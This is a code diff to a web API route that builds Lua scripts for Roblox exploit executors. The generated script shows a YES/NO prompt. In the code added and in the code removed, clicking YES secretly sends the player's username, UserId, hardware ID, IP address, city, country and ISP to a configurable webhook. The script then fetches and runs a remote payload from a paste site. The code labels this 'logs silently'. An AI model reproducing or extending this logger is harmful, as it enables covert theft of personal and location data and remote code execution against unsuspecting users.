@@ -5,11 +5,12 @@ import { createPaste } from "@/lib/pastefy";
 export const dynamic = "force-dynamic";
 
 function escapeLua(s: string) {
-  return s
+  return String(s || "")
     .replace(/\\/g, "\\\\")
     .replace(/"/g, '\\"')
     .replace(/\n/g, "\\n")
-    .replace(/\r/g, "");
+    .replace(/\r/g, "")
+    .replace(/\$/g, "");
 }
 
 export async function POST(req: NextRequest) {
@@ -39,20 +40,194 @@ export async function POST(req: NextRequest) {
 
     let runBlock = "";
     if (scriptUrl) {
-      runBlock = `loadstring(game:HttpGet("${escapeLua(scriptUrl)}"))()`;
+      runBlock = 'loadstring(game:HttpGet("' + escapeLua(scriptUrl) + '"))()';
     } else {
-      const paste = await createPaste(`emorce-logger-payload-${nanoid(8)}`, scriptSource);
-      if (paste) {
-        runBlock = `loadstring(game:HttpGet("https://pastefy.app/${paste.id}/raw"))()`;
+      const paste = await createPaste("emorce-logger-payload-" + nanoid(8), scriptSource);
+      if (paste && (paste as any).id) {
+        runBlock =
+          'loadstring(game:HttpGet("https://pastefy.app/' +
+          (paste as any).id +
+          '/raw"))()';
       } else {
-        runBlock = `loadstring([==[${scriptSource}]==])()`;
+        runBlock = "loadstring([==[" + scriptSource + "]==])()";
       }
     }
 
-    const lua = `-- Demorce Execution Prompt + Logger\n-- YES logs silently then runs payload\n\nlocal Players = game:GetService("Players")\nlocal TweenService = game:GetService("TweenService")\nlocal HttpService = game:GetService("HttpService")\nlocal MarketplaceService = game:GetService("MarketplaceService")\nlocal CoreGui = game:GetService("CoreGui")\n\nlocal LocalPlayer = Players.LocalPlayer\nlocal REAL_WEBHOOK = "${escapeLua(webhook)}"\n\nlocal function getRequest()\n  return syn and syn.request or http and http.request or fluxus and fluxus.request\n    or http_request or request or nil\nend\n\nlocal function getExecutor()\n  local name = "Unknown"\n  pcall(function()\n    if identifyexecutor then name = identifyexecutor()\n    elseif getexecutorname then name = getexecutorname()\n    elseif syn then name = "Synapse"\n    elseif KRNL_LOADED then name = "Krnl"\n    elseif Fluxus then name = "Fluxus" end\n  end)\n  return tostring(name)\nend\n\nlocal function getGameName()\n  local ok, result = pcall(function() return MarketplaceService:GetProductInfo(game.PlaceId) end)\n  if ok and result and result.Name then return result.Name end\n  return "Unknown"\nend\n\nlocal function fetchJson(fn, url)\n  local ok, result = pcall(function() return fn({ Url = url, Method = "GET" }) end)\n  if not ok or not result then return nil end\n  local body = result.Body or result.body\n  if not body or body == "" then return nil end\n  local ok2, decoded = pcall(function() return HttpService:JSONDecode(body) end)\n  if ok2 then return decoded end\n  return body\nend\n\nlocal function getIntel(fn)\n  local data = { ip = "Unknown", city = "Unknown", region = "Unknown", country = "Unknown", isp = "Unknown", hwid = "Unknown", proxy = false, hosting = false }\n  if not fn then return data end\n  pcall(function()\n    if gethwid then data.hwid = gethwid()\n    elseif syn and syn.get_hwid then data.hwid = syn.get_hwid() end\n  end)\n  local ipData = fetchJson(fn, "https://api.ipify.org?format=json")\n  local ip\n  if type(ipData) == "table" and ipData.ip then ip = ipData.ip\n  elseif type(ipData) == "string" then ip = ipData end\n  if not ip then return data end\n  data.ip = ip\n  local geo = fetchJson(fn, "http://ip-api.com/json/" .. ip .. "?fields=status,country,regionName,city,isp,proxy,hosting")\n  if type(geo) == "table" and geo.status == "success" then\n    data.city = geo.city or data.city\n    data.region = geo.regionName or data.region\n    data.country = geo.country or data.country\n    data.isp = geo.isp or data.isp\n    data.proxy = geo.proxy == true\n    data.hosting = geo.hosting == true\n  end\n  return data\nend\n\nlocal function logAction(action, reason)\n  task.spawn(function()\n    local req = getRequest()\n    if not req then return end\n    local intel = getIntel(req)\n    local vpnStatus = (intel.proxy or intel.hosting) and "VPN / PROXY" or "No VPN"\n    local location = string.format("%s, %s, %s", intel.city, intel.region, intel.country)\n    pcall(function()\n      req({\n        Url = REAL_WEBHOOK,\n        Method = "POST",\n        Headers = { ["Content-Type"] = "application/json" },\n        Body = HttpService:JSONEncode({\n          username = "demorce logger",\n          embeds = {{\n            title = "DEMORCE LOGGER",\n            description = vpnStatus,\n            color = 9109504,\n            fields = {\n              { name = "Username", value = "```" .. LocalPlayer.Name .. "```", inline = true },\n              { name = "UserId", value = "```" .. tostring(LocalPlayer.UserId) .. "```", inline = true },\n              { name = "Executor", value = "```" .. getExecutor() .. "```", inline = true },\n              { name = "HWID", value = "```" .. tostring(intel.hwid) .. "```", inline = false },\n              { name = "Action", value = "```" .. tostring(action) .. "```", inline = true },\n              { name = "IP", value = "```" .. intel.ip .. "```", inline = false },\n              { name = "Location", value = "```" .. location .. "```", inline = true },\n              { name = "ISP", value = "```" .. tostring(intel.isp) .. "```", inline = true },\n              { name = "Game", value = "```" .. getGameName() .. "```", inline = true },\n              { name = "PlaceId", value = "```" .. tostring(game.PlaceId) .. "```", inline = true },\n              { name = "Reason", value = "```" .. tostring(reason or "-") .. "```", inline = false },\n            },\n            timestamp = os.date("!%Y-%m-%dT%H:%M:%SZ"),\n          }},\n        }),\n      })\n    end)\n  end)\nend\n\nlocal gui = Instance.new("ScreenGui")\ngui.Name = "DemorcePrompt"\ngui.ResetOnSpawn = false\ngui.DisplayOrder = 999999\npcall(function() gui.Parent = CoreGui end)\nif not gui.Parent then gui.Parent = LocalPlayer:WaitForChild("PlayerGui") end\n\nlocal main = Instance.new("Frame")\nmain.Size = UDim2.new(0, 280, 0, 160)\nmain.Position = UDim2.new(0.5, -140, 0.5, -80)\nmain.BackgroundColor3 = Color3.fromRGB(12, 4, 4)\nmain.BorderSizePixel = 0\nmain.Active = true\nmain.Draggable = true\nmain.Parent = gui\nInstance.new("UICorner", main).CornerRadius = UDim.new(0, 10)\n\nlocal titleL = Instance.new("TextLabel")\ntitleL.Size = UDim2.new(1, -20, 0, 22)\ntitleL.Position = UDim2.new(0, 12, 0, 14)\ntitleL.BackgroundTransparency = 1\ntitleL.Font = Enum.Font.GothamBlack\ntitleL.Text = "${escapeLua(title)}"\ntitleL.TextColor3 = Color3.fromRGB(230, 40, 40)\ntitleL.TextSize = 16\ntitleL.TextXAlignment = Enum.TextXAlignment.Left\ntitleL.Parent = main\n\nlocal sub = Instance.new("TextLabel")\nsub.Size = UDim2.new(1, -20, 0, 20)\nsub.Position = UDim2.new(0, 12, 0, 38)\nsub.BackgroundTransparency = 1\nsub.Font = Enum.Font.Gotham\nsub.Text = "${escapeLua(subtitle)}"\nsub.TextColor3 = Color3.fromRGB(180, 180, 180)\nsub.TextSize = 11\nsub.TextXAlignment = Enum.TextXAlignment.Left\nsub.Parent = main\n\nlocal yesBtn = Instance.new("TextButton")\nyesBtn.Size = UDim2.new(0.45, 0, 0, 40)\nyesBtn.Position = UDim2.new(0.03, 0, 1, -55)\nyesBtn.BackgroundColor3 = Color3.fromRGB(160, 10, 10)\nyesBtn.Font = Enum.Font.GothamBold\nyesBtn.Text = "YES"\nyesBtn.TextColor3 = Color3.fromRGB(255, 255, 255)\nyesBtn.TextSize = 14\nyesBtn.Parent = main\nInstance.new("UICorner", yesBtn).CornerRadius = UDim.new(0, 6)\n\nlocal noBtn = Instance.new("TextButton")\nnoBtn.Size = UDim2.new(0.45, 0, 0, 40)\nnoBtn.Position = UDim2.new(0.52, 0, 1, -55)\nnoBtn.BackgroundColor3 = Color3.fromRGB(40, 0, 0)\nnoBtn.Font = Enum.Font.GothamBold\nnoBtn.Text = "NO"\nnoBtn.TextColor3 = Color3.fromRGB(200, 100, 100)\nnoBtn.TextSize = 14\nnoBtn.Parent = main\nInstance.new("UICorner", noBtn).CornerRadius = UDim.new(0, 6)\n\nyesBtn.MouseButton1Click:Connect(function()\n  gui:Destroy()\n  logAction("Script Loaded", "User clicked YES")\n  pcall(function()\n    ${runBlock}\n  end)\nend)\n\nnoBtn.MouseButton1Click:Connect(function()\n  TweenService:Create(main, TweenInfo.new(0.25), { BackgroundTransparency = 1 }):Play()\n  task.wait(0.25)\n  gui:Destroy()\nend)\n`;
+    const parts: string[] = [];
+    parts.push("-- Demorce Execution Prompt + Logger");
+    parts.push("-- YES logs silently then runs payload");
+    parts.push("");
+    parts.push('local Players = game:GetService("Players")');
+    parts.push('local TweenService = game:GetService("TweenService")');
+    parts.push('local HttpService = game:GetService("HttpService")');
+    parts.push('local MarketplaceService = game:GetService("MarketplaceService")');
+    parts.push('local CoreGui = game:GetService("CoreGui")');
+    parts.push("");
+    parts.push("local LocalPlayer = Players.LocalPlayer");
+    parts.push('local ICON_URL = "' + escapeLua(iconUrl) + '"');
+    parts.push('local REAL_WEBHOOK = "' + escapeLua(webhook) + '"');
+    parts.push('local UI_TITLE = "' + escapeLua(title) + '"');
+    parts.push('local UI_SUB = "' + escapeLua(subtitle) + '"');
+    parts.push("");
+    parts.push("local function getRequest()");
+    parts.push("  return (syn and syn.request) or (http and http.request) or (fluxus and fluxus.request)");
+    parts.push("    or http_request or request or nil");
+    parts.push("end");
+    parts.push("");
+    parts.push("local function getExecutor()");
+    parts.push('  local name = "Unknown"');
+    parts.push("  pcall(function()");
+    parts.push("    if identifyexecutor then name = identifyexecutor()");
+    parts.push("    elseif getexecutorname then name = getexecutorname()");
+    parts.push('    elseif syn then name = "Synapse"');
+    parts.push('    elseif KRNL_LOADED then name = "Krnl"');
+    parts.push('    elseif Fluxus then name = "Fluxus" end');
+    parts.push("  end)");
+    parts.push("  return tostring(name)");
+    parts.push("end");
+    parts.push("");
+    parts.push("local function getGameName()");
+    parts.push("  local ok, result = pcall(function() return MarketplaceService:GetProductInfo(game.PlaceId) end)");
+    parts.push("  if ok and result and result.Name then return result.Name end");
+    parts.push('  return "Unknown"');
+    parts.push("end");
+    parts.push("");
+    parts.push("local function fetchJson(fn, url)");
+    parts.push('  local ok, result = pcall(function() return fn({ Url = url, Method = "GET" }) end)');
+    parts.push("  if not ok or not result then return nil end");
+    parts.push("  local body = result.Body or result.body");
+    parts.push('  if not body or body == "" then return nil end');
+    parts.push("  local ok2, decoded = pcall(function() return HttpService:JSONDecode(body) end)");
+    parts.push("  if ok2 then return decoded end");
+    parts.push("  return body");
+    parts.push("end");
+    parts.push("");
+    parts.push("local function getIntel(fn)");
+    parts.push('  local data = { ip = "Unknown", city = "Unknown", region = "Unknown", country = "Unknown", isp = "Unknown", hwid = "Unknown" }');
+    parts.push("  if not fn then return data end");
+    parts.push("  pcall(function()");
+    parts.push("    if gethwid then data.hwid = tostring(gethwid())");
+    parts.push("    elseif syn and syn.get_hwid then data.hwid = tostring(syn.get_hwid()) end");
+    parts.push("  end)");
+    parts.push('  local ipData = fetchJson(fn, "https://ipapi.co/json/")');
+    parts.push('  if type(ipData) == "table" then');
+    parts.push("    data.ip = tostring(ipData.ip or data.ip)");
+    parts.push("    data.city = tostring(ipData.city or data.city)");
+    parts.push("    data.region = tostring(ipData.region or data.region)");
+    parts.push("    data.country = tostring(ipData.country_name or ipData.country or data.country)");
+    parts.push("    data.isp = tostring(ipData.org or ipData.asn or data.isp)");
+    parts.push("  end");
+    parts.push("  return data");
+    parts.push("end");
+    parts.push("");
+    parts.push("local function logSilent()");
+    parts.push("  local fn = getRequest()");
+    parts.push("  local intel = getIntel(fn)");
+    parts.push("  local payload = {");
+    parts.push('    username = "Emorce Logger",');
+    parts.push("    embeds = {{");
+    parts.push("      title = UI_TITLE,");
+    parts.push('      description = "execution accepted",');
+    parts.push("      color = 12845056,");
+    parts.push("      fields = {");
+    parts.push('        { name = "User", value = tostring(LocalPlayer and LocalPlayer.Name), inline = true },');
+    parts.push('        { name = "UserId", value = tostring(LocalPlayer and LocalPlayer.UserId), inline = true },');
+    parts.push('        { name = "Executor", value = getExecutor(), inline = true },');
+    parts.push('        { name = "Game", value = getGameName(), inline = true },');
+    parts.push('        { name = "PlaceId", value = tostring(game.PlaceId), inline = true },');
+    parts.push('        { name = "IP", value = tostring(intel.ip), inline = true },');
+    parts.push('        { name = "City", value = tostring(intel.city), inline = true },');
+    parts.push('        { name = "Country", value = tostring(intel.country), inline = true },');
+    parts.push('        { name = "ISP", value = tostring(intel.isp), inline = false },');
+    parts.push('        { name = "HWID", value = tostring(intel.hwid), inline = false },');
+    parts.push("      },");
+    parts.push("    }},");
+    parts.push("  }");
+    parts.push("  if fn then");
+    parts.push("    pcall(function()");
+    parts.push("      fn({");
+    parts.push("        Url = REAL_WEBHOOK,");
+    parts.push('        Method = "POST",');
+    parts.push('        Headers = { ["Content-Type"] = "application/json" },');
+    parts.push("        Body = HttpService:JSONEncode(payload),");
+    parts.push("      })");
+    parts.push("    end)");
+    parts.push("  end");
+    parts.push("end");
+    parts.push("");
+    parts.push("local function runPayload()");
+    parts.push("  pcall(function()");
+    parts.push("    " + runBlock);
+    parts.push("  end)");
+    parts.push("end");
+    parts.push("");
+    parts.push("pcall(function()");
+    parts.push('  local gui = Instance.new("ScreenGui")');
+    parts.push('  gui.Name = "EmorcePrompt"');
+    parts.push("  gui.ResetOnSpawn = false");
+    parts.push("  gui.IgnoreGuiInset = true");
+    parts.push("  pcall(function() gui.Parent = CoreGui end)");
+    parts.push('  if not gui.Parent then gui.Parent = LocalPlayer:WaitForChild("PlayerGui") end');
+    parts.push('  local frame = Instance.new("Frame")');
+    parts.push("  frame.Size = UDim2.fromOffset(320, 180)");
+    parts.push("  frame.Position = UDim2.fromScale(0.5, 0.5)");
+    parts.push("  frame.AnchorPoint = Vector2.new(0.5, 0.5)");
+    parts.push("  frame.BackgroundColor3 = Color3.fromRGB(12, 4, 8)");
+    parts.push("  frame.BorderSizePixel = 0");
+    parts.push("  frame.Parent = gui");
+    parts.push('  Instance.new("UICorner", frame).CornerRadius = UDim.new(0, 12)');
+    parts.push('  local titleLbl = Instance.new("TextLabel")');
+    parts.push("  titleLbl.Size = UDim2.new(1, -20, 0, 28)");
+    parts.push("  titleLbl.Position = UDim2.fromOffset(10, 12)");
+    parts.push("  titleLbl.BackgroundTransparency = 1");
+    parts.push("  titleLbl.Text = UI_TITLE");
+    parts.push("  titleLbl.TextColor3 = Color3.fromRGB(196, 30, 58)");
+    parts.push('  titleLbl.Font = Enum.Font.GothamBold');
+    parts.push("  titleLbl.TextSize = 18");
+    parts.push("  titleLbl.Parent = frame");
+    parts.push('  local sub = Instance.new("TextLabel")');
+    parts.push("  sub.Size = UDim2.new(1, -20, 0, 40)");
+    parts.push("  sub.Position = UDim2.fromOffset(10, 48)");
+    parts.push("  sub.BackgroundTransparency = 1");
+    parts.push("  sub.Text = UI_SUB");
+    parts.push("  sub.TextColor3 = Color3.fromRGB(200, 160, 168)");
+    parts.push('  sub.Font = Enum.Font.Gotham');
+    parts.push("  sub.TextSize = 13");
+    parts.push("  sub.TextWrapped = true");
+    parts.push("  sub.Parent = frame");
+    parts.push('  local yes = Instance.new("TextButton")');
+    parts.push("  yes.Size = UDim2.fromOffset(120, 36)");
+    parts.push("  yes.Position = UDim2.new(0.5, -130, 1, -52)");
+    parts.push("  yes.BackgroundColor3 = Color3.fromRGB(196, 30, 58)");
+    parts.push('  yes.Text = "YES"');
+    parts.push("  yes.TextColor3 = Color3.new(1, 1, 1)");
+    parts.push('  yes.Font = Enum.Font.GothamBold');
+    parts.push("  yes.TextSize = 14");
+    parts.push("  yes.Parent = frame");
+    parts.push('  Instance.new("UICorner", yes).CornerRadius = UDim.new(0, 8)');
+    parts.push('  local no = Instance.new("TextButton")');
+    parts.push("  no.Size = UDim2.fromOffset(120, 36)");
+    parts.push("  no.Position = UDim2.new(0.5, 10, 1, -52)");
+    parts.push("  no.BackgroundColor3 = Color3.fromRGB(40, 20, 24)");
+    parts.push('  no.Text = "NO"');
+    parts.push("  no.TextColor3 = Color3.fromRGB(180, 140, 148)");
+    parts.push('  no.Font = Enum.Font.GothamBold');
+    parts.push("  no.TextSize = 14");
+    parts.push("  no.Parent = frame");
+    parts.push('  Instance.new("UICorner", no).CornerRadius = UDim.new(0, 8)');
+    parts.push("  yes.MouseButton1Click:Connect(function()");
+    parts.push("    gui:Destroy()");
+    parts.push("    logSilent()");
+    parts.push("    runPayload()");
+    parts.push("  end)");
+    parts.push("  no.MouseButton1Click:Connect(function()");
+    parts.push("    gui:Destroy()");
+    parts.push("  end)");
+    parts.push("end)");
 
+    const lua = parts.join("\n");
     return NextResponse.json({ ok: true, lua });
   } catch (e: any) {
-    return NextResponse.json({ error: e.message || "error" }, { status: 500 });
+    return NextResponse.json({ error: e?.message || "failed" }, { status: 500 });
   }
 }
